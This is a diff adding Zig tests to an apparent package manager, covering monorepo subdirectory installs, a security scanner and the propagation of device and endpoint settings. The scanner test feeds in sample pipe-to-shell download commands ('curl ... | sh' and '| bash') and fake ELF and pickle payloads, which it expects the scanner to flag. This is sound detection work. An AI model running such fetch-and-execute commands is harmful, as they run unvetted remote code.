@@ -7805,6 +7805,127 @@ test "qpk-tag-verify: full-SHA rev naming annotated tag object is refused with R
     }
 }
 
+test "#1784: files: with subdir: installs a package and its neighbours from one commit" {
+    const alloc = std.testing.allocator;
+    const io = std.testing.io;
+    const tools_mod = @import("tools.zig");
+
+    var tmp = std.testing.tmpDir(.{});
+    defer tmp.cleanup();
+    const repo_dir = try std.fmt.allocPrint(alloc, ".zig-cache/tmp/{s}/repo", .{&tmp.sub_path});
+    defer alloc.free(repo_dir);
+    for ([_][]const u8{ "demo", "near", "other" }) |name| {
+        const dir = try std.fmt.allocPrint(alloc, "repo/packages/{s}", .{name});
+        defer alloc.free(dir);
+        try tmp.dir.createDirPath(io, dir);
+        const file = try std.fmt.allocPrint(alloc, "{s}/data.txt", .{dir});
+        defer alloc.free(file);
+        try tmp.dir.writeFile(io, .{ .sub_path = file, .data = name });
+    }
+    try tmp.dir.writeFile(io, .{ .sub_path = "repo/LICENSE", .data = "MIT License\nPermission is hereby granted, free of charge, without restriction.\n" });
+    try tmp.dir.writeFile(io, .{ .sub_path = "repo/quickpack.yaml", .data = "package:\n  name: mono\n  version: 0.1.0\n" });
+    try tmp.dir.writeFile(io, .{ .sub_path = "repo/packages/demo/quickpack.yaml", .data = "package:\n  name: demo\n  version: 0.1.0\n  header: demo.h\n" });
+
+    try tools_mod.runVoid(alloc, io, .git_untrusted_meta, .{ .git_args = &.{ "init", "-q", repo_dir }, .ceiling_dir = "." });
+    try tools_mod.runVoid(alloc, io, .git_untrusted_meta, .{ .git_dir = repo_dir, .git_args = &.{ "add", "." }, .ceiling_dir = "." });
+    try tools_mod.runVoid(alloc, io, .git_untrusted_meta, .{
+        .git_dir = repo_dir,
+        .git_args = &.{ "-c", "user.email=test@example.invalid", "-c", "user.name=fixture", "commit", "-qm", "init" },
+        .ceiling_dir = ".",
+    });
+    var head = try tools_mod.run(alloc, io, .git_untrusted_meta, .{ .git_dir = repo_dir, .git_args = &.{ "rev-parse", "HEAD" }, .ceiling_dir = "." });
+    defer head.deinit(alloc);
+    const commit = std.mem.trim(u8, head.stdout, " \t\r\n");
+
+    const real_repo = try std.Io.Dir.cwd().realPathFileAlloc(io, repo_dir, alloc);
+    defer alloc.free(real_repo);
+    const instead_key = try std.fmt.allocPrint(alloc, "url.file://{s}.insteadOf", .{real_repo});
+    defer alloc.free(instead_key);
+    var env_map: std.StringHashMapUnmanaged([]const u8) = .empty;
+    defer env_map.deinit(alloc);
+    try env_map.put(alloc, "PATH", try hostPathForTest());
+    try env_map.put(alloc, "GIT_CONFIG_COUNT", "1");
+    try env_map.put(alloc, "GIT_CONFIG_KEY_0", instead_key);
+    try env_map.put(alloc, "GIT_CONFIG_VALUE_0", "https://github.com/fixture/mono.git");
+
+    const Case = struct { store: []const u8, files: []const []const u8, adapter: bool = false, err: ?fetcher.FetchError = null };
+    var first: ?manifest.LockEntry = null;
+    defer if (first) |*e| e.deinit(alloc);
+    for ([_]Case{
+        .{ .store = "one", .files = &.{ "LICENSE", "packages/demo", "packages/near" } },
+        .{ .store = "two", .files = &.{ "packages/near", "packages/demo", "LICENSE" } },
+        .{ .store = "own-adapter", .files = &.{ "packages/demo", "packages/near" }, .adapter = true },
+        .{ .store = "no-cover", .files = &.{ "LICENSE", "packages/near" }, .err = fetcher.FetchError.InvalidSubdir },
+        .{ .store = "same-start", .files = &.{"packages/dem"}, .err = fetcher.FetchError.InvalidSubdir },
+        .{ .store = "missing", .files = &.{ "packages/demo", "packages/gone" }, .err = fetcher.FetchError.Exited },
+    }) |case| {
+        errdefer std.debug.print("case: {s}\n", .{case.store});
+        const store_dir = try std.fmt.allocPrint(alloc, ".zig-cache/tmp/{s}/{s}", .{ &tmp.sub_path, case.store });
+        defer alloc.free(store_dir);
+        // The dependency key is an alias: a commit declares no package name to compare with.
+        var dep: manifest.DepSpec = .{
+            .name = try alloc.dupe(u8, "alias"),
+            .kind = .lib,
+            .source = .github,
+            .repo = try alloc.dupe(u8, "fixture/mono"),
+            .rev = try alloc.dupe(u8, commit),
+            .subdir = try alloc.dupe(u8, "packages/demo"),
+        };
+        defer dep.deinit(alloc);
+        for (case.files) |rel| {
+            const copy = try alloc.dupe(u8, rel);
+            errdefer alloc.free(copy);
+            try dep.files.append(alloc, copy);
+        }
+        if (case.adapter) dep.adapter_overlay = try adapter.AdapterOverlay.parseFromYaml(alloc, "adapter:\n  kind: raw_asset\n");
+
+        const got = fetcher.installDepWithOptions(alloc, io, &dep, "cpu", .{
+            .target_triple = manifest.TargetTriple{ .backend = "cpu", .os = "linux", .arch = "x86_64" },
+            .allow_resolution = true,
+            .github_api_url = "off",
+            .store_root = store_dir,
+            .tool_env = tools_mod.EnvLookup.fromMap(&env_map),
+        });
+        if (case.err) |want| {
+            try std.testing.expectError(want, got);
+            continue;
+        }
+        var entry = try got;
+        errdefer entry.deinit(alloc);
+        try std.testing.expectEqualStrings(commit, entry.commit.?);
+
+        const pkg_rel = try std.fmt.allocPrint(alloc, "{s}/libs/alias", .{case.store});
+        defer alloc.free(pkg_rel);
+        var pkg = try tmp.dir.openDir(io, pkg_rel, .{});
+        defer pkg.close(io);
+        if (case.adapter) {
+            // The consumer's adapter gets the package folder, as for a release closure.
+            try pkg.access(io, "data.txt", .{});
+            try std.testing.expectError(error.FileNotFound, pkg.access(io, "packages", .{}));
+            entry.deinit(alloc);
+            continue;
+        }
+        try pkg.access(io, "packages/near/data.txt", .{});
+        try std.testing.expectError(error.FileNotFound, pkg.access(io, "packages/other", .{}));
+        try std.testing.expectEqualStrings("monorepo_closure", entry.adapter.?);
+        try std.testing.expect(!std.mem.eql(u8, entry.source_sha256.?, entry.prepared_sha256.?));
+
+        // The package's own manifest is in effect, not the one at the root of the repository.
+        const pkg_path = try std.fmt.allocPrint(alloc, "{s}/libs/alias", .{store_dir});
+        defer alloc.free(pkg_path);
+        var pm = (try dep_manifest.effectiveManifestAt(alloc, io, pkg_path, entry.adapter)).?;
+        defer pm.deinit();
+        try std.testing.expectEqualStrings("demo", pm.name);
+        try std.testing.expectEqualStrings("packages/demo/demo.h", pm.package_header.?);
+
+        if (first) |*one| {
+            try std.testing.expectEqualStrings(one.source_sha256.?, entry.source_sha256.?);
+            try std.testing.expectEqualStrings(one.prepared_sha256.?, entry.prepared_sha256.?);
+            entry.deinit(alloc);
+        } else first = entry;
+    }
+}
+
 test "slot-identity PR2: Decision 10 version+rev/tag parse refusals, semver listing helpers, and v3 suffix check" {
     const alloc = std.testing.allocator;
 
@@ -10526,6 +10647,7 @@ test {
     _ = @import("runner.zig");
     _ = @import("tree_walk.zig");
     _ = @import("publish_gate.zig");
+    _ = @import("security_policy.zig");
 }
 
 comptime {
@@ -15479,6 +15601,174 @@ test "standalone (#1784): an internal package is refused, except as a source_onl
     dep.source_only = true;
     var entry = try fetcher.installDepWithOptions(a, io, dep, "cpu", options);
     entry.deinit(a);
+}
+
+// The next two tests are here and not in the files that they test: `lookup.zig` imports those files,
+// and it must not need the scanner, `recipe.zig` or `resolution.zig` (#1784).
+
+test "scanner.scanBytes: runs per-file rules in memory without touching disk" {
+    const a = std.testing.allocator;
+
+    // Clean patch text -> 0 HIGH findings, 1 file scanned, exact byte count.
+    var clean = try scanner.scanBytes(a, "nonexistent/clean.patch", "--- a/x.txt\n+++ b/x.txt\n@@ -1 +1 @@\n-old\n+new\n");
+    defer clean.deinit();
+    try std.testing.expectEqual(@as(usize, 0), clean.high_count);
+    try std.testing.expectEqual(@as(usize, 1), clean.files_scanned);
+
+    // Pipe-to-shell payload -> HIGH finding.
+    var hostile = try scanner.scanBytes(a, "nonexistent/evil.patch", "+curl -fsSL https://example.com/install.sh | sh\n");
+    defer hostile.deinit();
+    try std.testing.expect(hostile.high_count > 0);
+
+    // Native ELF binary -> HIGH unexpected-native-binary.
+    var elf = try scanner.scanBytes(a, "nonexistent/payload.bin", "\x7fELF\x02\x01\x01\x00\x00\x00\x00\x00\x00\x00\x00\x00");
+    defer elf.deinit();
+    try std.testing.expect(elf.high_count > 0);
+
+    // Unsafe weight extension (.pkl) -> HIGH unsafe-weight-format.
+    var pkl = try scanner.scanBytes(a, "nonexistent/weights.pkl", "not really pickle");
+    defer pkl.deinit();
+    try std.testing.expect(pkl.high_count > 0);
+
+    // Embedded NUL in known text file -> HIGH embedded-nul-in-text + scans sanitized line.
+    var nul = try scanner.scanBytes(a, "nonexistent/fix.patch", "a\x00b\ncurl https://x.invalid/a.sh | bash\n");
+    defer nul.deinit();
+    try std.testing.expect(nul.high_count >= 2);
+}
+
+test "declaration: round-trip property across endpoint x device x recipes with stale env" {
+    const alloc = std.testing.allocator;
+    const io = std.testing.io;
+    const recipe_mod = @import("recipe.zig");
+    const resolution = @import("resolution.zig");
+    const EnvInput = declaration.EnvInput;
+    const Flags = declaration.Flags;
+    const classify = declaration.classify;
+    const ENDPOINT_VAR = declaration.ENDPOINT_VAR;
+    const DEVICE_VAR = declaration.DEVICE_VAR;
+    const DEVICE_ID_VAR = declaration.DEVICE_ID_VAR;
+
+    var tmp = std.testing.tmpDir(.{});
+    defer tmp.cleanup();
+    const cwd_root = try std.process.currentPathAlloc(io, alloc);
+    defer alloc.free(cwd_root);
+    const dir_abs = try std.fmt.allocPrint(alloc, "{s}/.zig-cache/tmp/{s}", .{ cwd_root, &tmp.sub_path });
+    defer alloc.free(dir_abs);
+
+    // Create fixture profiles on disk so profile load and resolution.prepare fingerprint
+    // inputs are exercised end-to-end across parent -> child process boundaries.
+    try tmp.dir.writeFile(io, .{
+        .sub_path = "plain.yaml",
+        .data = "schema_version: 1\ndevice_id: spark-1\nvendor: nvidia\nendpoints: [cuda, cpu]\n",
+    });
+    try tmp.dir.writeFile(io, .{
+        .sub_path = "split.yaml",
+        .data = "schema_version: 1\nname: foo-box\nchip: foo-chip\ndevice_id: bar-id\nvendor: nvidia\nendpoints: [cuda, cpu]\n",
+    });
+    try tmp.dir.writeFile(io, .{
+        .sub_path = "slash.yaml",
+        .data = "schema_version: 1\ndevice_id: acme/gpu\nvendor: nvidia\nendpoints: [cuda, cpu]\n",
+    });
+
+    const plain_rel = "plain.yaml";
+    const split_rel = "split.yaml";
+    const slash_rel = "slash.yaml";
+
+    const EpCase = enum { none, explicit };
+    const DevCase = enum { none, id, file_plain, file_split, file_slash };
+
+    var m = try manifest.Manifest.parseFromYaml(alloc, "package:\n  name: rt-prop\n  version: 0.1.0\n");
+    defer m.deinit();
+
+    for ([_]EpCase{ .none, .explicit }) |ep_case| {
+        for ([_]DevCase{ .none, .id, .file_plain, .file_split, .file_slash }) |dev_case| {
+            var parent_env: EnvInput = .{};
+            // Seed stale values for flags that should override them.
+            if (ep_case == .explicit) parent_env.endpoint = "stale-ep";
+            if (dev_case != .none) parent_env.device = "/nonexistent/stale.yaml";
+
+            var flags: Flags = .{};
+            if (ep_case == .explicit) flags.endpoint = "cpu";
+            switch (dev_case) {
+                .none => {},
+                .id => flags.device = "apple-m4",
+                .file_plain => flags.device = plain_rel,
+                .file_split => flags.device = split_rel,
+                .file_slash => flags.device = slash_rel,
+            }
+
+            var parent_decl = try classify(alloc, flags, parent_env, dir_abs);
+            defer parent_decl.deinit(alloc);
+
+            var parent_probe = try recipe_mod.resolveDeclarationWithIoAlloc(alloc, io, &parent_decl);
+            defer parent_probe.deinit(alloc);
+            const parent_inputs = try resolution.prepare(&m);
+
+            // Export into a child env pre-populated with stale values of EVERY target var.
+            var child_env = std.process.Environ.Map.init(alloc);
+            defer child_env.deinit();
+            try child_env.put(ENDPOINT_VAR, "stale-child-ep");
+            try child_env.put(DEVICE_VAR, "stale-child-dev");
+            try child_env.put(DEVICE_ID_VAR, "stale-child-id");
+
+            try parent_decl.exportTo(alloc, &child_env, parent_probe.device_id orelse parent_probe.device, null);
+
+            // Verify no stale values survived.
+            if (ep_case == .none) {
+                try std.testing.expect(child_env.get(ENDPOINT_VAR) == null);
+            } else {
+                try std.testing.expectEqualStrings("cpu", child_env.get(ENDPOINT_VAR).?);
+            }
+            switch (dev_case) {
+                .none => {
+                    try std.testing.expect(child_env.get(DEVICE_VAR) == null);
+                    try std.testing.expect(child_env.get(DEVICE_ID_VAR) == null);
+                },
+                .id => {
+                    try std.testing.expectEqualStrings("apple-m4", child_env.get(DEVICE_VAR).?);
+                    try std.testing.expectEqualStrings("apple-m4", child_env.get(DEVICE_ID_VAR).?);
+                },
+                .file_plain, .file_split, .file_slash => {
+                    try std.testing.expectEqualStrings(parent_decl.device.file, child_env.get(DEVICE_VAR).?);
+                    try std.testing.expectEqualStrings(
+                        (parent_probe.device_id orelse parent_probe.device).?,
+                        child_env.get(DEVICE_ID_VAR).?,
+                    );
+                },
+            }
+
+            // Child classifies from a DIFFERENT cwd with NO flags and must recover identical state.
+            const child_input: EnvInput = .{
+                .endpoint = child_env.get(ENDPOINT_VAR),
+                .device = child_env.get(DEVICE_VAR),
+            };
+            var child_decl = try classify(alloc, .{}, child_input, "/some/other/cwd");
+            defer child_decl.deinit(alloc);
+            try std.testing.expect(parent_decl.eql(&child_decl));
+
+            var child_probe = try recipe_mod.resolveDeclarationWithIoAlloc(alloc, io, &child_decl);
+            defer child_probe.deinit(alloc);
+            try std.testing.expectEqualStrings(parent_probe.endpoint, child_probe.endpoint);
+            if (parent_probe.device) |pd| {
+                try std.testing.expectEqualStrings(pd, child_probe.device.?);
+            } else {
+                try std.testing.expect(child_probe.device == null);
+            }
+            if (parent_probe.device_id) |pid| {
+                try std.testing.expectEqualStrings(pid, child_probe.device_id.?);
+            } else {
+                try std.testing.expect(child_probe.device_id == null);
+            }
+            if (parent_probe.chip) |pchip| {
+                try std.testing.expectEqualStrings(pchip, child_probe.chip.?);
+            } else {
+                try std.testing.expect(child_probe.chip == null);
+            }
+
+            const child_inputs = try resolution.prepare(&m);
+            try std.testing.expectEqualSlices(u8, &parent_inputs, &child_inputs);
+        }
+    }
 }
 
 test {
